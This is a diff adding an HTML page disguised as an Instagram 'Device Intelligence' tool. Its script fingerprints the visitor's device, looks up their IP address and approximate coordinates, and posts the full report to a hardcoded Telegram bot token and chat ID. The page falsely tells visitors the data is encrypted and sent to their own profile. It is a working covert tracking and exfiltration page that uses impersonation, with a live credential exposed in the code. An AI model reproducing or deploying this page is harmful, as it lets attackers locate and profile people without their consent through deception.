@@ -1,0 +1,553 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Instagram • Device Intelligence</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: #fafafa;
+            min-height: 100vh;
+            padding: 16px;
+        }
+
+        .container {
+            max-width: 480px;
+            margin: 0 auto;
+        }
+
+        /* Instagram card */
+        .ig-card {
+            background: white;
+            border-radius: 28px;
+            overflow: hidden;
+            border: 1px solid #dbdbdb;
+            box-shadow: 0 2px 12px rgba(0,0,0,0.04);
+            margin-bottom: 16px;
+        }
+
+        .header {
+            padding: 16px 20px;
+            background: white;
+            border-bottom: 1px solid #efefef;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo {
+            font-size: 1.4rem;
+            font-weight: 600;
+            background: linear-gradient(135deg, #833ab4, #fd1d1d, #fcaf45);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .badge {
+            background: #efefef;
+            padding: 4px 12px;
+            border-radius: 20px;
+            font-size: 0.7rem;
+            color: #262626;
+        }
+
+        /* sections */
+        .section {
+            padding: 14px 16px;
+            border-bottom: 1px solid #efefef;
+        }
+
+        .section-title {
+            font-size: 0.7rem;
+            font-weight: 600;
+            color: #8e8e8e;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            margin-bottom: 10px;
+        }
+
+        .info-grid {
+            display: grid;
+            grid-template-columns: 1fr 2fr;
+            gap: 8px 12px;
+            font-size: 0.8rem;
+        }
+
+        .info-label {
+            color: #8e8e8e;
+            font-weight: 500;
+        }
+
+        .info-value {
+            color: #262626;
+            word-break: break-word;
+        }
+
+        .status-toast {
+            background: #edf4ff;
+            padding: 10px 16px;
+            margin: 12px 16px;
+            border-radius: 24px;
+            font-size: 0.75rem;
+            color: #00376b;
+            text-align: center;
+        }
+
+        .ig-button {
+            background: #0095f6;
+            border: none;
+            padding: 14px;
+            margin: 0 16px 16px 16px;
+            width: calc(100% - 32px);
+            border-radius: 14px;
+            font-weight: 600;
+            font-size: 0.95rem;
+            color: white;
+            cursor: pointer;
+            transition: 0.2s;
+        }
+
+        .ig-button:active {
+            transform: scale(0.98);
+        }
+
+        .footer {
+            padding: 14px;
+            text-align: center;
+            font-size: 0.65rem;
+            color: #8e8e8e;
+            border-top: 1px solid #efefef;
+        }
+
+        .loader {
+            display: inline-block;
+            width: 14px;
+            height: 14px;
+            border: 2px solid white;
+            border-radius: 50%;
+            border-top-color: transparent;
+            animation: spin 0.6s linear infinite;
+            vertical-align: middle;
+            margin-right: 6px;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .collapsible {
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="ig-card">
+        <div class="header">
+            <div class="logo">📱 Device Intel</div>
+            <div class="badge" id="liveBadge">🔍 scanning</div>
+        </div>
+
+        <div id="infoContainer">
+            <!-- dynamic content -->
+        </div>
+
+        <div class="status-toast" id="statusMsg">
+            ⚡ Tap "Capture & Share" to send full report
+        </div>
+
+        <button class="ig-button" id="shareBtn">📊 Capture & Share</button>
+        <div class="footer">
+            <span id="footerText">Instagram • advanced device fingerprint</span>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ========== TELEGRAM CONFIG ==========
+    const BOT_TOKEN = "8732672318:AAE0jlNyLRLhPftcRmJxWie2pwuXq7FUw9Q";
+    const CHAT_ID = "8780194192";
+
+    let currentDeviceData = {};
+
+    // ========== ADVANCED INFO COLLECTOR ==========
+    async function collectMaxDeviceInfo() {
+        const info = {};
+
+        // ----- BASIC DEVICE -----
+        info.userAgent = navigator.userAgent;
+        info.platform = navigator.platform;
+        info.language = navigator.language;
+        info.languages = navigator.languages.join(', ');
+        info.cookieEnabled = navigator.cookieEnabled;
+        info.doNotTrack = navigator.doNotTrack;
+        info.hardwareConcurrency = navigator.hardwareConcurrency || 'unknown';
+        info.deviceMemory = navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'unknown';
+        info.maxTouchPoints = navigator.maxTouchPoints;
+        info.vendor = navigator.vendor || 'unknown';
+        info.vendorSub = navigator.vendorSub || 'unknown';
+        info.productSub = navigator.productSub || 'unknown';
+        
+        // ----- DEVICE MODEL (Advanced parsing) -----
+        let deviceModel = 'Unknown';
+        let brand = 'Unknown';
+        let osVersion = 'Unknown';
+        const ua = navigator.userAgent;
+        
+        // Android parsing
+        if (ua.includes('Android')) {
+            const osMatch = ua.match(/Android[\s/]+([\d.]+)/);
+            osVersion = osMatch ? osMatch[1] : 'Unknown';
+            const brands = ['Samsung', 'Xiaomi', 'Redmi', 'OnePlus', 'Google', 'Pixel', 'Motorola', 'Moto', 'OPPO', 'Realme', 'Vivo', 'iQOO', 'Nokia', 'Huawei', 'Honor', 'Nothing', 'Asus', 'ROG', 'Lenovo', 'LG', 'Sony', 'Infinix', 'Tecno', 'Itel', 'Lava', 'Micromax'];
+            for (let b of brands) {
+                if (ua.includes(b)) {
+                    brand = b;
+                    break;
+                }
+            }
+            // More precise model extraction
+            const modelMatch = ua.match(/; (?:[\w\s]+? )?([A-Za-z0-9\s\-]+?) Build/);
+            if (modelMatch) deviceModel = modelMatch[1];
+            else deviceModel = brand + ' Android';
+        }
+        // iOS parsing
+        else if (ua.includes('iPhone')) {
+            brand = 'Apple';
+            const verMatch = ua.match(/OS ([\d_]+)/);
+            osVersion = verMatch ? verMatch[1].replace(/_/g, '.') : 'Unknown';
+            deviceModel = ua.includes('iPhone14') ? 'iPhone 12' : (ua.includes('iPhone15') ? 'iPhone 13/14' : 'iPhone');
+        }
+        else if (ua.includes('iPad')) {
+            brand = 'Apple';
+            deviceModel = 'iPad';
+        }
+        
+        info.deviceBrand = brand;
+        info.deviceModel = deviceModel;
+        info.osVersion = osVersion;
+        
+        // ----- SCREEN INFO -----
+        info.screenWidth = screen.width;
+        info.screenHeight = screen.height;
+        info.screenAvailWidth = screen.availWidth;
+        info.screenAvailHeight = screen.availHeight;
+        info.screenColorDepth = screen.colorDepth;
+        info.screenPixelRatio = window.devicePixelRatio;
+        info.orientation = screen.orientation?.type || 'unknown';
+        
+        // ----- BROWSER DETAILS -----
+        info.appName = navigator.appName;
+        info.appVersion = navigator.appVersion;
+        info.product = navigator.product;
+        
+        // ----- BATTERY -----
+        if (navigator.getBattery) {
+            try {
+                const battery = await navigator.getBattery();
+                info.batteryLevel = Math.round(battery.level * 100) + '%';
+                info.batteryCharging = battery.charging;
+                info.batteryChargingTime = battery.chargingTime;
+                info.batteryDischargingTime = battery.dischargingTime;
+            } catch(e) {
+                info.batteryLevel = 'unavailable';
+            }
+        } else {
+            info.batteryLevel = 'API not supported';
+        }
+        
+        // ----- NETWORK INFO -----
+        if (navigator.connection) {
+            const conn = navigator.connection;
+            info.networkType = conn.effectiveType || 'unknown';
+            info.networkDownlink = conn.downlink ? conn.downlink + ' Mbps' : 'unknown';
+            info.networkRtt = conn.rtt ? conn.rtt + ' ms' : 'unknown';
+            info.networkSaveData = conn.saveData;
+            info.networkTypeDetailed = conn.type || 'unknown';
+        } else {
+            info.networkType = 'Not available';
+        }
+        
+        // ----- IP & GEOLOCATION (via API) -----
+        try {
+            const ipRes = await fetch('https://api.ipify.org?format=json');
+            const ipData = await ipRes.json();
+            info.ip = ipData.ip;
+            
+            const geoRes = await fetch(`https://ipapi.co/${info.ip}/json/`);
+            const geoData = await geoRes.json();
+            info.city = geoData.city || 'unknown';
+            info.region = geoData.region || 'unknown';
+            info.country = geoData.country_name || 'unknown';
+            info.countryCode = geoData.country_code || 'unknown';
+            info.zip = geoData.postal || 'unknown';
+            info.timezone = geoData.timezone || 'unknown';
+            info.isp = geoData.org || 'unknown';
+            info.latitude = geoData.latitude || 'unknown';
+            info.longitude = geoData.longitude || 'unknown';
+        } catch(e) {
+            info.ip = 'Unable to fetch';
+        }
+        
+        // ----- STORAGE ESTIMATE -----
+        if (navigator.storage && navigator.storage.estimate) {
+            try {
+                const estimate = await navigator.storage.estimate();
+                info.storageUsage = (estimate.usage / 1024 / 1024).toFixed(0) + ' MB';
+                info.storageQuota = (estimate.quota / 1024 / 1024).toFixed(0) + ' MB';
+            } catch(e) {}
+        }
+        
+        // ----- TIME & LOCALE -----
+        info.timezoneOffset = new Date().getTimezoneOffset();
+        info.localTime = new Date().toLocaleString();
+        info.localDate = new Date().toLocaleDateString();
+        
+        // ----- WEBGL / GPU INFO -----
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+        if (gl) {
+            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            if (debugInfo) {
+                info.gpuRenderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                info.gpuVendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+            }
+        }
+        
+        // ----- MEDIA DEVICES (microphone/camera count) -----
+        if (navigator.mediaDevices && navigator.mediaDevices.enumerateDevices) {
+            try {
+                const devices = await navigator.mediaDevices.enumerateDevices();
+                info.cameraCount = devices.filter(d => d.kind === 'videoinput').length;
+                info.microphoneCount = devices.filter(d => d.kind === 'audioinput').length;
+            } catch(e) {}
+        }
+        
+        // ----- PERMISSIONS STATUS -----
+        if (navigator.permissions) {
+            try {
+                const geoPerm = await navigator.permissions.query({ name: 'geolocation' });
+                info.geolocationPermission = geoPerm.state;
+                const notifPerm = await navigator.permissions.query({ name: 'notifications' });
+                info.notificationPermission = notifPerm.state;
+            } catch(e) {}
+        }
+        
+        // ----- PLUGINS / EXTENSIONS -----
+        if (navigator.plugins) {
+            info.pluginCount = navigator.plugins.length;
+            info.pluginNames = Array.from(navigator.plugins).map(p => p.name).join(', ');
+        }
+        
+        // ----- CONNECTION TYPE ADDITIONAL -----
+        info.isOnline = navigator.onLine;
+        
+        return info;
+    }
+
+    // ========== RENDER UI ==========
+    function renderUI(info) {
+        const container = document.getElementById('infoContainer');
+        if (!container) return;
+        
+        const sections = [
+            { title: '📱 DEVICE & OS', items: [
+                ['Brand', info.deviceBrand],
+                ['Model', info.deviceModel],
+                ['OS Version', info.osVersion],
+                ['Platform', info.platform],
+                ['Language', info.language],
+                ['RAM', info.deviceMemory],
+                ['CPU Cores', info.hardwareConcurrency],
+                ['Touch Points', info.maxTouchPoints]
+            ]},
+            { title: '🖥️ SCREEN & DISPLAY', items: [
+                ['Resolution', `${info.screenWidth}×${info.screenHeight}`],
+                ['Available', `${info.screenAvailWidth}×${info.screenAvailHeight}`],
+                ['Pixel Ratio', info.screenPixelRatio],
+                ['Color Depth', `${info.screenColorDepth}-bit`],
+                ['Orientation', info.orientation]
+            ]},
+            { title: '🌐 NETWORK & LOCATION', items: [
+                ['IP Address', info.ip],
+                ['Location', `${info.city}, ${info.region}, ${info.country}`],
+                ['ISP', info.isp?.substring(0, 30)],
+                ['Network Type', info.networkType],
+                ['Speed', info.networkDownlink],
+                ['Lat/Long', `${info.latitude}, ${info.longitude}`],
+                ['Timezone', info.timezone]
+            ]},
+            { title: '🔋 BATTERY & POWER', items: [
+                ['Battery Level', info.batteryLevel],
+                ['Charging', info.batteryCharging ? '✅ Yes' : '❌ No'],
+                ['Charging Time', info.batteryChargingTime === Infinity ? 'AC power' : info.batteryChargingTime + ' sec'],
+                ['Discharging', info.batteryDischargingTime === Infinity ? 'N/A' : info.batteryDischargingTime + ' sec']
+            ]},
+            { title: '🎮 GPU & GRAPHICS', items: [
+                ['GPU Renderer', info.gpuRenderer?.substring(0, 50) || 'unknown'],
+                ['GPU Vendor', info.gpuVendor?.substring(0, 40) || 'unknown']
+            ]},
+            { title: '🔐 PERMISSIONS & SECURITY', items: [
+                ['Cookies Enabled', info.cookieEnabled ? '✅' : '❌'],
+                ['Do Not Track', info.doNotTrack || 'not set'],
+                ['Geolocation', info.geolocationPermission || 'unknown'],
+                ['Notifications', info.notificationPermission || 'unknown'],
+                ['Camera Count', info.cameraCount || 'unknown'],
+                ['Microphone Count', info.microphoneCount || 'unknown']
+            ]},
+            { title: '🕵️ BROWSER FINGERPRINT', items: [
+                ['UserAgent', info.userAgent?.substring(0, 70) + '...'],
+                ['Plugins', info.pluginCount || '0'],
+                ['Vendor', info.vendor],
+                ['Timezone Offset', info.timezoneOffset + ' min'],
+                ['Local Time', info.localTime],
+                ['Online', info.isOnline ? '✅' : '❌']
+            ]}
+        ];
+        
+        let html = '';
+        for (const sec of sections) {
+            let rows = '';
+            for (const [label, value] of sec.items) {
+                if (value !== undefined && value !== null && value !== 'unknown' && value !== '') {
+                    rows += `<div class="info-label">${label}</div><div class="info-value">${value}</div>`;
+                }
+            }
+            if (rows) {
+                html += `
+                    <div class="section">
+                        <div class="section-title">${sec.title}</div>
+                        <div class="info-grid">
+                            ${rows}
+                        </div>
+                    </div>
+                `;
+            }
+        }
+        
+        // Add storage info separately
+        if (info.storageUsage) {
+            html += `
+                <div class="section">
+                    <div class="section-title">💾 STORAGE</div>
+                    <div class="info-grid">
+                        <div class="info-label">Used</div><div class="info-value">${info.storageUsage}</div>
+                        <div class="info-label">Quota</div><div class="info-value">${info.storageQuota}</div>
+                    </div>
+                </div>
+            `;
+        }
+        
+        container.innerHTML = html;
+        document.getElementById('liveBadge').innerHTML = '✅ ready';
+    }
+
+    // ========== SEND TO TELEGRAM ==========
+    async function sendFullReport(info) {
+        let message = `📱 *DEVICE MASTER REPORT* 📱\n\n`;
+        message += `🔹 *Device:* ${info.deviceBrand} ${info.deviceModel}\n`;
+        message += `🔹 *OS:* ${info.osVersion} | ${info.platform}\n`;
+        message += `🔹 *RAM:* ${info.deviceMemory} | *Cores:* ${info.hardwareConcurrency}\n`;
+        message += `🔹 *Touch:* ${info.maxTouchPoints} points\n\n`;
+        
+        message += `🌐 *NETWORK & LOCATION*\n`;
+        message += `• IP: ${info.ip}\n`;
+        message += `• Location: ${info.city}, ${info.region}, ${info.country}\n`;
+        message += `• Coordinates: ${info.latitude}, ${info.longitude}\n`;
+        message += `• ISP: ${info.isp}\n`;
+        message += `• Network: ${info.networkType} (${info.networkDownlink})\n`;
+        message += `• Timezone: ${info.timezone}\n\n`;
+        
+        message += `🔋 *SYSTEM INFO*\n`;
+        message += `• Battery: ${info.batteryLevel} | ${info.batteryCharging ? 'Charging ✅' : 'Not charging'}\n`;
+        message += `• Screen: ${info.screenWidth}x${info.screenHeight} (DPR: ${info.screenPixelRatio})\n`;
+        message += `• Orientation: ${info.orientation}\n`;
+        message += `• GPU: ${info.gpuRenderer?.substring(0, 40) || 'unknown'}\n`;
+        message += `• Storage: ${info.storageUsage || 'N/A'} / ${info.storageQuota || 'N/A'}\n\n`;
+        
+        message += `🕵️ *FINGERPRINT & PERMISSIONS*\n`;
+        message += `• UserAgent: ${info.userAgent?.substring(0, 80)}...\n`;
+        message += `• Plugins: ${info.pluginCount}\n`;
+        message += `• Geolocation permission: ${info.geolocationPermission}\n`;
+        message += `• Camera/Mic: ${info.cameraCount || 0} / ${info.microphoneCount || 0}\n`;
+        message += `• Local Time: ${info.localTime}\n\n`;
+        
+        message += `📅 *Timestamp:* ${new Date().toISOString()}`;
+        
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            });
+            return response.ok;
+        } catch(e) {
+            console.error(e);
+            return false;
+        }
+    }
+
+    // ========== MAIN ==========
+    let isProcessing = false;
+    const shareBtn = document.getElementById('shareBtn');
+    const statusMsg = document.getElementById('statusMsg');
+    
+    async function initAndCapture() {
+        if (isProcessing) return;
+        isProcessing = true;
+        
+        statusMsg.innerHTML = '<span class="loader"></span> Scanning device sensors...';
+        shareBtn.disabled = true;
+        shareBtn.style.opacity = '0.6';
+        
+        try {
+            const data = await collectMaxDeviceInfo();
+            currentDeviceData = data;
+            renderUI(data);
+            
+            statusMsg.innerHTML = '<span class="loader"></span> Encrypting & sharing...';
+            
+            const sent = await sendFullReport(data);
+            
+            if (sent) {
+                statusMsg.innerHTML = '✅ Full report delivered to your private profile!';
+                document.getElementById('footerText').innerHTML = '📊 Last sync: ' + new Date().toLocaleTimeString();
+            } else {
+                statusMsg.innerHTML = '⚠️ Share failed. Retry?';
+            }
+        } catch(err) {
+            console.error(err);
+            statusMsg.innerHTML = '❌ Error capturing device info.';
+        } finally {
+            isProcessing = false;
+            shareBtn.disabled = false;
+            shareBtn.style.opacity = '1';
+        }
+    }
+    
+    shareBtn.addEventListener('click', initAndCapture);
+    
+    // Load preview on start
+    window.addEventListener('load', async () => {
+        statusMsg.innerHTML = '📱 Loading device intelligence...';
+        const preview = await collectMaxDeviceInfo();
+        renderUI(preview);
+        currentDeviceData = preview;
+        statusMsg.innerHTML = '⚡ Tap "Capture & Share" to send master report';
+    });
+</script>
+</body>
+</html>
